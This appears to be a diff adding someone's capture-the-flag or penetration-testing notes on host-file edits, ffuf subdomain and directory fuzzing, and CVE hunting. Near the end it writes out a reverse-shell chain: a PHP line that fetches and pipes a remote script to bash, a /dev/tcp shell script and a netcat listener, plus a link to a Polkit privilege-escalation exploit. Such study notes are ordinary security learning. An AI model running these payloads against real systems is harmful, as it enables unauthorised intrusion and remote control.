@@ -118,3 +118,42 @@ outputs uid
 then 
 shell
 then look for the flag 
+
+
+
+
+echo "ipaddress domain" | sudo tee -a /etc/hosts
+tee writes to both terminal and temp file
+
+
+subdomain - discovery - ffuf 
+looks for subdomains through vhosts fuzzing can be formatted subdomain.mainurl or maindomainurl.subdomain
+- format 
+#actual word Host in -H 'Host: FUZZ.Target.url' so like 'Host: google.com'
+ffuf -w /usr/share/wordlists/secLists/Discovery/DNS/bitquark-subdomains-top100000.txt:FUZZ -u TargetURL -H 'Host: FUZZ.Target.url' -fw 4 -t 10
+- fw = fitler response amount 
+-t amount of threads/ processes at a time 
+
+if no other subdomain is found then we can look for directories - 
+like - ffuf -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt:FUZZ \ -u URL \-ic -t 100
+or dirbuster 
+
+UNABLE TO FIND The IP Address? -
+add to the etc/hosts 
+echo "ipaddress website" | sudo tee -a /etc/hosts
+
+Questions to ask google if a website Content management system if they publcially discolse their version on a certian endpoint. 
+Then find CVE ID's for that year- see if you can find one
+reverse shell when you can 
+example 
+<?php system("curl MYIPADDRESS:8080/rev.sh|bash"); ?> inside of the config in JIMBA For example 
+then in our system making the rev.sh like echo -e '#!/bin/bash\nsh -i >& /dev/tcp/MYIPADDRESS/4444 0>&1' > rev.sh
+then have a http server with ip 8080 running
+then nc -lnvp 4444 - since we used 4444 in our rev.sh file - 
+ USE ss -tlpn to view the active ports 
+
+to find the verison for wordpress- use https://www.wappalyzer.com/extension
+
+
+Poclist - Privilege Escalation
+https://github.com/secnigma/CVE-2021-3560-Polkit-Privilege-Esclation
